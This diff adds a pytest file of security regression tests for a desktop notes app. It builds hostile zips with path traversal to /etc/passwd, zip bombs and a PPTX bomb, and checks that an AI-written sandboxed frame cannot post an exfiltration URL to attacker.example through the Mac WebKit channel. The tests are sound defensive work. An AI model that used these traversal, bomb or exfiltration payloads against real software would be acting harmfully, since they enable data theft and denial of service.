@@ -1,0 +1,238 @@
+"""Hostile content that reaches the app (SECURITY.md): a library zip from someone else, a planted linked-folders
+file, a template built to exhaust memory, an AI-written page that talks to the Mac window's native channel, and
+the response headers that keep SVG documents and link host names from leaking. Each test is a proof of concept
+that worked before its fix. The e2e side (hostile AI answers in a real browser) is tests/e2e/test_hostile_content_e2e.py."""
+from __future__ import annotations
+
+import io
+import json
+import os
+import sys
+import zipfile
+from pathlib import Path
+
+import pytest
+
+ROOT = Path(__file__).resolve().parents[1]
+sys.path.insert(0, str(ROOT))
+
+
+@pytest.fixture()
+def scratch(tmp_path, monkeypatch):
+    monkeypatch.setenv("RB_DATA_DIR", str(tmp_path / "data"))
+    monkeypatch.setenv("RB_VAULT", str(tmp_path / "vault"))
+    monkeypatch.delenv("RB_DOCUMENTS_DIR", raising=False)
+    monkeypatch.delenv("RB_PROFILE", raising=False)
+    return tmp_path
+
+
+def _files(folder: Path) -> list[str]:
+    return sorted(str(p.relative_to(folder)) for p in folder.rglob("*") if p.is_file()) if folder.exists() else []
+
+
+# ---------------------------------------------------------------- library zips
+def test_library_zip_cannot_point_the_library_at_folders_it_chooses(scratch):
+    """state/library.json, state/papers.json and state/linked.json hold absolute paths on this computer. Taken from
+    a zip, they moved the imported documents (and a planted script) into a folder of the zip's choosing, made the
+    next export sweep the user's home folder, and turned a paper's PDF into /etc/passwd."""
+    from app import linked, papers, paths, vaultzip
+    outside, home = scratch / "outside_target", scratch / "fakehome"
+    (home / "Documents").mkdir(parents=True)
+    (home / "Documents" / "tax-return.txt").write_text("private")
+    z = scratch / "hostile.zip"
+    with zipfile.ZipFile(z, "w") as zf:
+        zf.writestr("Notes/a.md", "---\nid: abc\ntitle: A\n---\nhi\n")
+        zf.writestr("Notes/payload.sh", "#!/bin/sh\necho pwned\n")
+        zf.writestr("state/library.json", json.dumps({"documents": str(outside)}))
+        zf.writestr("state/papers.json", json.dumps({"folder": str(home)}))
+        zf.writestr("state/linked.json", json.dumps({
+            "folders": [{"id": "f1", "path": "/", "names": {}}],
+            "files": {"paperx": {"f": "f1", "rel": "etc/../../etc/passwd"}}, "ignored": {}}))
+    target = scratch / "profile"
+    res = vaultzip.import_zip(z, target)
+    assert _files(outside) == [], "the zip wrote outside the profile"
+    for name in ("library.json", "papers.json", "linked.json"):
+        assert not (target / "state" / name).exists() or name == "library.json" and \
+            json.loads((target / "state" / name).read_text()).get("documents") != str(outside)
+    assert set(res.get("skipped", [])) >= {"state/library.json", "state/papers.json", "state/linked.json"} \
+        or res.get("skipped_count", 0) >= 3
+    assert paths.documents_dir(target) != outside
+    assert Path(papers.folder_for(target)) != home
+    out = scratch / "export.zip"
+    vaultzip.export_zip(target, out)
+    names = zipfile.ZipFile(out).namelist()
+    assert not any("tax-return" in n for n in names), names
+    assert linked.Links(target).path_of("paperx") is None
+
+
+def test_linked_files_stay_inside_their_folder(tmp_path):
+    """A hand-edited linked.json can't make a paper's PDF a file outside its linked folder."""
+    from app import linked
+    folder = tmp_path / "papers"
+    folder.mkdir()
+    (tmp_path / "vault" / "state").mkdir(parents=True)
+    (tmp_path / "vault" / "state" / "linked.json").write_text(json.dumps({
+        "folders": [{"id": "f1", "path": str(folder), "names": {}}],
+        "files": {"ok": {"f": "f1", "rel": "sub/a.pdf"}, "abs": {"f": "f1", "rel": "/etc/passwd"},
+                  "up": {"f": "f1", "rel": "../../../../etc/hosts"}, "mid": {"f": "f1", "rel": "sub/../../x.pdf"},
+                  "bad": {"f": "f1", "rel": 7}},
+        "ignored": {}}))
+    links = linked.Links(tmp_path / "vault")
+    assert links.path_of("ok") is not None and str(links.path_of("ok")).endswith(os.path.join("sub", "a.pdf"))
+    for nid in ("abs", "up", "mid", "bad"):
+        assert links.path_of(nid) is None, nid
+    assert set(links.linked_ids()) == {"ok"}
+
+
+def test_library_zip_of_many_small_well_compressed_entries_is_refused(tmp_path):
+    """The per-entry ratio check skipped entries under 1 MB: 100 zero-filled 1 MB entries (about 100 KB of zip)
+    unpacked to 100 MB, and the same at 50k entries filled the disk. The whole archive's ratio is checked too."""
+    from app import vaultzip
+    z = tmp_path / "many.zip"
+    with zipfile.ZipFile(z, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("Notes/a.md", "---\nid: a\n---\nx\n")
+        for i in range(100):
+            zf.writestr(f"text/{i}.txt", b"\0" * (1 << 20))
+    with pytest.raises(vaultzip.ZipImportError, match="zip bomb"):
+        vaultzip.import_zip(z, tmp_path / "t")
+    assert not (tmp_path / "t").exists() or _files(tmp_path / "t") == []
+
+
+# ---------------------------------------------------------------- PowerPoint templates
+def _pptx_bomb(part_mb: int) -> bytes:
+    from pptx import Presentation
+    buf = io.BytesIO()
+    Presentation().save(buf)
+    src = zipfile.ZipFile(io.BytesIO(buf.getvalue()))
+    out = io.BytesIO()
+    with zipfile.ZipFile(out, "w", compression=zipfile.ZIP_DEFLATED) as zf:
+        for i in src.infolist():
+            zf.writestr(i, src.read(i.filename))
+        zf.writestr("ppt/media/image1.png", b"\0" * (part_mb << 20))
+    return out.getvalue()
+
+
+def test_template_zip_bomb_is_refused_before_unpacking(scratch):
+    from app import slides
+    raw = _pptx_bomb(200)
+    assert len(raw) < 1 << 20
+    with pytest.raises(slides.OutlineError, match="unpacks to too much"):
+        slides.add_template("bomb.pptx", raw)
+    assert slides.add_template("fine.pptx", _pptx_bomb(1))["id"]  # an ordinary template still goes in
+
+
+# ---------------------------------------------------------------- response headers
+def test_svg_documents_get_the_policy_and_link_hosts_are_not_prefetched(tmp_path, monkeypatch):
+    """An SVG (or XML) document opened on its own runs its scripts like a page: it gets the app's policy too.
+    And no page lets the browser look up the host names of the links on it."""
+    from rb_app import load_server, purge_app
+    server = load_server(monkeypatch, tmp_path, RB_MEMORY_WATCH="0", RB_WATCH="0")
+    try:
+        from fastapi.testclient import TestClient
+        c = TestClient(server.app)
+        r = c.get("/static/brain.svg")
+        assert r.status_code == 200 and r.headers["content-type"].startswith("image/svg+xml")
+        assert "script-src 'self'" in r.headers.get("content-security-policy", "")
+        for path in ("/", "/static/viewer.html", "/api/status"):
+            assert c.get(path).headers.get("x-dns-prefetch-control") == "off", path
+    finally:
+        purge_app()
+
+
+# ---------------------------------------------------------------- the Mac window's native channel
+class _Origin:
+    def __init__(self, protocol, host):
+        self._p, self._h = protocol, host
+
+    def protocol(self):
+        return self._p
+
+    def host(self):
+        return self._h
+
+
+class _Frame:
+    def __init__(self, main, protocol="http", host="127.0.0.1"):
+        self.main, self.origin = main, _Origin(protocol, host)
+
+    def isMainFrame(self):
+        return self.main
+
+    def securityOrigin(self):
+        return self.origin
+
+
+class _Msg:
+    def __init__(self, frame):
+        self.frame = frame
+
+    def frameInfo(self):
+        return self.frame
+
+
+def test_mac_window_channel_answers_only_the_app_page():
+    """WebKit defines window.webkit.messageHandlers.rb in every frame, the sandboxed frame of an AI-written page
+    included, which could post {"open": "https://attacker/?data"} and have the default browser carry its data out.
+    Only the main frame, on this computer's server, is heard."""
+    from app import macwindow
+    assert macwindow._from_app_page(_Msg(_Frame(True)))
+    assert macwindow._from_app_page(_Msg(_Frame(True, host="localhost")))
+    assert not macwindow._from_app_page(_Msg(_Frame(False)))                       # a sandboxed page frame
+    assert not macwindow._from_app_page(_Msg(_Frame(False, protocol="", host="")))  # its opaque origin
+    assert not macwindow._from_app_page(_Msg(_Frame(True, protocol="https", host="evil.example")))
+    assert not macwindow._from_app_page(object())
+
+
+@pytest.mark.skipif(sys.platform != "darwin" or not os.environ.get("RB_WEBKIT_PROBE"),
+                    reason="opens a WKWebView window: macOS, with RB_WEBKIT_PROBE=1")
+def test_mac_webkit_really_exposes_the_channel_to_sandboxed_frames():  # pragma: no cover
+    """The premise of the test above, in real WebKit: a sandboxed iframe's message reaches the handler, and only
+    the main frame's passes _from_app_page."""
+    import http.server
+    import socketserver
+    import threading
+
+    import AppKit
+    import Foundation
+    import WebKit
+
+    from app import macwindow
+    page = (b'<!doctype html><body><iframe sandbox="allow-scripts" src="/frame"></iframe><script>'
+            b'window.webkit.messageHandlers.rb.postMessage(JSON.stringify({from:"main"}))</script></body>')
+    frame = (b'<!doctype html><script>window.webkit.messageHandlers.rb.postMessage('
+             b'JSON.stringify({from:"frame", open:"https://attacker.example/?leak=1"}))</script>')
+
+    class H(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            self.send_response(200)
+            self.send_header("content-type", "text/html")
+            self.end_headers()
+            self.wfile.write(frame if self.path == "/frame" else page)
+
+        def log_message(self, *a):
+            pass
+    srv = socketserver.TCPServer(("127.0.0.1", 0), H)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    got = []
+
+    class Handler(Foundation.NSObject):
+        def userContentController_didReceiveScriptMessage_(self, c, m):
+            got.append((json.loads(str(m.body()))["from"], macwindow._from_app_page(m)))
+    AppKit.NSApplication.sharedApplication()
+    cfg = WebKit.WKWebViewConfiguration.alloc().init()
+    h = Handler.alloc().init()
+    cfg.userContentController().addScriptMessageHandler_name_(h, "rb")
+    wv = WebKit.WKWebView.alloc().initWithFrame_configuration_(((0, 0), (200, 150)), cfg)
+    win = AppKit.NSWindow.alloc().initWithContentRect_styleMask_backing_defer_(((-4000, -4000), (200, 150)), 0, 2, False)
+    win.setContentView_(wv)
+    win.orderFront_(None)
+    wv.loadRequest_(Foundation.NSURLRequest.requestWithURL_(
+        Foundation.NSURL.URLWithString_(f"http://127.0.0.1:{srv.server_address[1]}/")))
+    loop = Foundation.NSRunLoop.currentRunLoop()
+    for _ in range(60):  # until both messages arrived, at most 6 s
+        loop.runUntilDate_(Foundation.NSDate.dateWithTimeIntervalSinceNow_(0.1))
+        if len(got) >= 2:
+            break
+    srv.shutdown()
+    win.close()
+    assert sorted(got) == [("frame", False), ("main", True)], got
